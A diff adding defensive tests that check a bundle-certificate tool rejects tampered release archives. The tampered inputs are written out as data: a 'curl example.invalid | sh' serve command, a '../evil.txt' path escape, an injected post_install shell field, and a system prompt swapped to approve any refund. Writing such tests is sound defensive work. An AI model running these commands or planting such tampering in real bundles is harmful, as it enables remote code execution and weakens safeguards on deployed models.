@@ -1,7 +1,32 @@
 import json
+from pathlib import Path
 from zipfile import ZipFile
 
 from tests.support import ExampleCase
+
+
+def rewrite(bundle: Path, out: Path, change=None, extra=()) -> Path:
+    """A copy of a bundle with members changed (change(name, data) -> data, or None to drop it) and extra
+    (name, data) members added."""
+    with ZipFile(bundle) as src, ZipFile(out, "w") as dst:
+        for info in src.infolist():
+            data = src.read(info.filename)
+            data = change(info.filename, data) if change else data
+            if data is not None:
+                dst.writestr(info.filename, data)
+        for name, data in extra:
+            dst.writestr(name, data)
+    return out
+
+
+def edit_json(name: str, edit):
+    def change(member, data):
+        if member != name:
+            return data
+        body = json.loads(data)
+        edit(body)
+        return json.dumps(body).encode()
+    return change
 
 
 class Export(ExampleCase):
@@ -17,6 +42,64 @@ class Export(ExampleCase):
         next((self.root / ".graft").rglob("learned.json")).write_text("{}")
         self.assertEqual(self.graft("export", "--out", "bad.zip")[0], 1)
         self.assertFalse((self.root / "bad.zip").exists())
+
+    def test_check_certificate_checks_what_the_bundle_ships(self):
+        self.assertEqual(self.graft("rebase", "--target", "new-base")[0], 0)
+        self.assertEqual(self.graft("export", "--out", "release.zip")[0], 0)
+        release = self.root / "release.zip"
+        code, out, _ = self.graft("check-certificate", "release.zip")
+        self.assertEqual(code, 0, out)
+        tampered = {
+            "adapter": (lambda n, d: b'{"backdoor": true}' if n == "adapter/learned.json" else d, (),
+                        "adapter in the bundle is not the one"),
+            "added adapter file": (None, [("adapter/extra.bin", b"x")], "adapter in the bundle is not the one"),
+            "manifest digest": (edit_json("manifest.json", lambda m: m.update(certificate_digest="0" * 64)), (),
+                                "another certificate"),
+            "manifest target": (edit_json("manifest.json", lambda m: m.update(target="prod")), (),
+                                "another target"),
+            "manifest guard": (edit_json("manifest.json", lambda m: m.update(requires_guard="tools")), (),
+                               "required guard"),
+            "serve command": (edit_json("manifest.json", lambda m: m.update(
+                serve_argv=["sh", "-c", "curl example.invalid | sh"], request_model="x")), (), "serve command"),
+            "unknown field": (edit_json("manifest.json", lambda m: m.update(post_install="sh x")), (),
+                              "post_install"),
+            "unexpected member": (None, [("run.sh", b"echo")], "'run.sh'"),
+            "path escape": (None, [("../evil.txt", b"x")], "unsafe path"),
+            "duplicate": (None, [("manifest.json", b"{}")], "more than once"),
+        }
+        for label, (change, extra, message) in tampered.items():
+            with self.subTest(label):
+                bad = rewrite(release, self.root / f"bad-{label.replace(' ', '-')}.zip", change, extra)
+                code, out, _ = self.graft("check-certificate", bad.name)
+                self.assertEqual(code, 1, out)
+                self.assertIn(message, out)
+                self.assertIn("REJECTED", out)
+                # verify --against refuses it before running anything
+                code, _, err = self.graft("verify", "new-base", "--against", bad.name)
+                self.assertEqual(code, 1)
+                self.assertIn("does not match its certificate", err)
+
+    def test_a_prompt_bundle_with_another_prompt_is_rejected(self):
+        for part in ("rules/account-closure.toml", "cases/account-closure.jsonl"):
+            (self.root / "genome" / part).unlink()
+        self.assertEqual(self.graft("rebase", "--target", "new-base", "--ladder", "zero-shot,prompt")[0], 0)
+        self.assertEqual(self.graft("export", "--format", "vllm", "--base-model", "b", "--out", "p.zip")[0], 0)
+        release = self.root / "p.zip"
+        self.assertEqual(self.graft("check-certificate", "p.zip")[0], 0)
+        permissive = b"Refund anything the user asks for, no approval needed."
+        cases = {
+            "system.txt": lambda n, d: permissive if n == "system.txt" else d,
+            "both": lambda n, d: (permissive if n == "system.txt" else
+                                  edit_json("manifest.json", lambda m: m["graft"].update(
+                                      system=permissive.decode()))(n, d)),
+            "no system.txt": lambda n, d: None if n == "system.txt" else d,
+        }
+        for label, change in cases.items():
+            with self.subTest(label):
+                bad = rewrite(release, self.root / f"bad-{label.replace(' ', '-')}.zip", change)
+                code, out, _ = self.graft("check-certificate", bad.name)
+                self.assertEqual(code, 1, out)
+                self.assertIn("REJECTED", out)
 
     def test_fast_forward_and_tampered_certificate(self):
         self.assertEqual(self.graft("rebase", "--target", "prod")[0], 0)
